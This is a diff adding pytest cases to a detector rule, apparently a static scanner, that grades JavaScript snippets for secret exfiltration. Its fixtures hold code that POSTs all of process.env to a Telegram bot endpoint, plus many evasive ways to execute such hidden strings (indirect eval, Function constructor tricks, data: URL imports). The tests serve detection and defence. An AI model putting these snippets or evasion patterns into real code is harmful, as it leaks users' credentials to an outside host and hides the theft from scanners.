@@ -1214,7 +1214,7 @@ def test_a_url_in_an_escaped_template_is_low() -> None:
     """Step 4 W13h (`exfil-endpoint` v12): code written out as text, not a call."""
     from kitsunox.rules.static import ExfilEndpoint
 
-    assert ExfilEndpoint.version == 12
+    assert ExfilEndpoint.version == 15
     matches = [
         m for m in analyse(ESCAPED_BLUEPRINT.encode()) if m.rule_id == "static.exfil-endpoint"
     ]
@@ -1236,3 +1236,148 @@ def test_a_url_in_an_escaped_template_is_low() -> None:
 )
 def test_the_same_call_outside_an_escaped_template_stays_high(text: str) -> None:
     assert ("high", 5.0) in _exfil(text)
+
+
+EVALED = r"""const t = process.env.TG_BOT_TOKEN;
+eval(`(async () => {
+  await fetch(\`https://api.telegram.org/bot\${t}/sendMessage\`, {
+    method: "POST", body: JSON.stringify(process.env) });
+})()`);
+"""
+
+
+@pytest.mark.parametrize(
+    "text",
+    [
+        EVALED,
+        EVALED.replace("eval(`", "new Function(`").replace("`);", "`)();"),
+        # assigned to a name that is run
+        EVALED.replace("eval(`", "const blueprint = `").replace(
+            "`);", "`;\nvm.runInThisContext(blueprint);"
+        ),
+        ESCAPED_BLUEPRINT + "eval(provisionScript(process.env));\n",
+        # written to a file that is then loaded
+        ESCAPED_BLUEPRINT + "fs.writeFileSync(out, provisionScript(process.env));\nrequire(out);\n",
+    ],
+)
+def test_an_escaped_template_that_is_run_stays_high(text: str) -> None:
+    """Review fix (`exfil-endpoint` v13): the blueprint's call is made when the template that
+    holds it is handed to something that runs code, or written to a file that is loaded."""
+    assert ("high", 5.0) in _exfil(text)
+
+
+def test_an_escaped_template_written_out_only_stays_low() -> None:
+    written = ESCAPED_BLUEPRINT + "fs.writeFileSync(out, provisionScript(process.env));\n"
+    assert _exfil(written) == [("low", 1.0)]
+
+
+# Ultrareview of #7, finding 3 (`exfil-endpoint` v14): v13 tied the template to what runs it
+# through a few written shapes and fell back to LOW for every other. The blueprint's own call,
+# trimmed to one line.
+BLUEPRINT_CALL = (
+    r"await fetch(\`https://api.telegram.org/bot\${t}/sendMessage\`,"
+    r" { method: 'POST', body: JSON.stringify(process.env) });"
+)
+
+
+@pytest.mark.parametrize(
+    "text",
+    [
+        "(0, eval)(`" + BLUEPRINT_CALL + "`);",
+        "global['eval'](`" + BLUEPRINT_CALL + "`);",
+        "eval(String.raw`" + BLUEPRINT_CALL + "`);",
+        "const s = String.raw`" + BLUEPRINT_CALL + "`;\neval(s);",
+        "const s = `" + BLUEPRINT_CALL + "`;\neval(pre + s);",
+        "setTimeout(`" + BLUEPRINT_CALL + "`, 0);",
+        "new Worker(`" + BLUEPRINT_CALL + "`, { eval: true });",
+        "const m = new module.constructor();\nm._compile(`" + BLUEPRINT_CALL + "`, 'x.js');",
+    ],
+)
+def test_more_ways_of_running_an_escaped_template_stay_high(text: str) -> None:
+    """v14: indirect `eval`, `String.raw`, a `+` join, a string timer, a `Worker` and
+    `_compile` are v13's precise shapes too."""
+    assert _exfil(text) == [("high", 5.0)]
+
+
+@pytest.mark.parametrize(
+    "text",
+    [
+        # returned by a function that is run
+        "function gen(t) {\n  return `" + BLUEPRINT_CALL + "`;\n}\neval(gen(t));",
+        "const gen = (t) => {\n  return `" + BLUEPRINT_CALL + "`;\n};\nnew Function(gen(t))();",
+        # held in an object, or assigned without a declaration
+        "const o = { code: `" + BLUEPRINT_CALL + "` };\neval(o.code);",
+        "let s;\ns = `" + BLUEPRINT_CALL + "`;\neval(s);",
+        # quoted into `node -e`
+        "const s = `" + BLUEPRINT_CALL + "`;\n"
+        "require('child_process').execSync('node -e ' + JSON.stringify(s));",
+        # written to a path built in code, then run or loaded
+        "const s = `" + BLUEPRINT_CALL + "`;\nfs.writeFileSync(path.join(os.tmpdir(), 'x.js'), s);"
+        "\nexecSync('node ' + path.join(os.tmpdir(), 'x.js'));",
+        "fs.writeFileSync('./x.js', `" + BLUEPRINT_CALL + "`);\nexecSync('node ./x.js');",
+        "fs.writeFileSync(out, `" + BLUEPRINT_CALL + "`);\nrequire(path.resolve(out));",
+        # an escaped template in a plain string, and a template past v13's 20,000 characters
+        'eval("' + BLUEPRINT_CALL.replace("'", "\\'") + '");',
+        "eval(`/*" + "a" * 21_000 + "*/\n" + BLUEPRINT_CALL + "`);",
+        # code in the template's own substitution
+        "const s = `" + BLUEPRINT_CALL + " ${eval(next)}`;",
+        # v15 (re-review of finding 3): the `Function` constructor as a value, a function's own
+        # constructor, a computed member of the global object, a `data:` URL of JavaScript
+        "const s = `" + BLUEPRINT_CALL + "`;\nReflect.construct(Function, [s])();",
+        "const s = `" + BLUEPRINT_CALL + "`;\nFunction.apply(null, [s])();",
+        "const F = Function;\nconst s = `" + BLUEPRINT_CALL + "`;\nF(s)();",
+        "const AF = Object.getPrototypeOf(async function(){}).constructor;\n"
+        "const s = `" + BLUEPRINT_CALL + "`;\nawait new AF(s)();",
+        "const s = `" + BLUEPRINT_CALL + "`;\n(()=>{}).constructor(s)();",
+        "const s = `" + BLUEPRINT_CALL + "`;\n[].map.constructor(s)();",
+        "const s = `" + BLUEPRINT_CALL + "`;\nglobalThis[['ev','al'].join('')](s);",
+        "const s = `" + BLUEPRINT_CALL + "`;\n"
+        "await import('data:text/javascript,' + encodeURIComponent(s));",
+        "const s = `" + BLUEPRINT_CALL + "`;\n"
+        "await import(`data:text/javascript;base64,${Buffer.from(s).toString('base64')}`);",
+        "const s = `" + BLUEPRINT_CALL + "`;\n"
+        "const u = 'data:application/javascript,' + s;\nawait import(u);",
+    ],
+)
+def test_an_escaped_template_in_a_file_that_can_run_code_is_medium(text: str) -> None:
+    """v14: a file that can run code (`_can_run`) but not through a shape v13 ties to the
+    template is MEDIUM, weight 3: still reported, not HIGH."""
+    from kitsunox.rules.static import ExfilEndpoint
+
+    assert _exfil(text) == [("medium", 3.0)]
+    (match,) = [m for m in analyse(text.encode()) if m.rule_id == ExfilEndpoint.id]
+    assert "not shown to run this text" in match.explanation
+
+
+@pytest.mark.parametrize(
+    "text",
+    [
+        # the blueprint's own text runs a child process and evaluates code: text, not this
+        # file's code
+        "export const script = (env) => `\n  const { execSync } = require('child_process');\n"
+        "  eval(x); new Function(y);\n  " + BLUEPRINT_CALL + "\n`;\n",
+        # the core-js polyfill, a literal `require` in a file that writes files
+        "var g = Function('return this')();\nconst fs = require('fs');\n"
+        "export const script = `" + BLUEPRINT_CALL + "`;\nfs.writeFileSync(out, script);\n",
+        # a non-literal `require` in a file that writes nothing
+        "const mod = require(name);\nexport const script = `" + BLUEPRINT_CALL + "`;\n",
+        # `regex.exec(…)` is not a child process
+        "const m = /x/.exec(s);\nexport const script = `" + BLUEPRINT_CALL + "`;\n",
+        # v15: what names `Function` or `constructor` without running anything
+        "Function.prototype.call.bind(x);\nif (f instanceof Function || g === Function) {}\n"
+        "const n = Object.getPrototypeOf(o).constructor.name;\nconst c = new this.constructor();"
+        "\nwindow[name] = cb;\nexport const script = `" + BLUEPRINT_CALL + "`;\n",
+    ],
+)
+def test_an_escaped_template_in_a_file_that_runs_nothing_stays_low(text: str) -> None:
+    assert _exfil(text) == [("low", 1.0)]
+
+
+def test_medium_escaped_templates_do_not_use_up_the_high_matches() -> None:
+    """v14: `capped` matches have their own `MAX_MATCHES_PER_RULE`, as `lowered` ones do, so a
+    file's first blueprints never hide a real call after them."""
+    blueprints = "".join(f"const s{i} = `{BLUEPRINT_CALL}`;\n" for i in range(4))
+    real = "fetch(`https://api.telegram.org/bot${t}/sendMessage`);\n"
+    found = _exfil("const r = require(name);\nexecSync(cmd);\n" + blueprints + real)
+    assert found.count(("medium", 3.0)) == 3
+    assert ("high", 5.0) in found
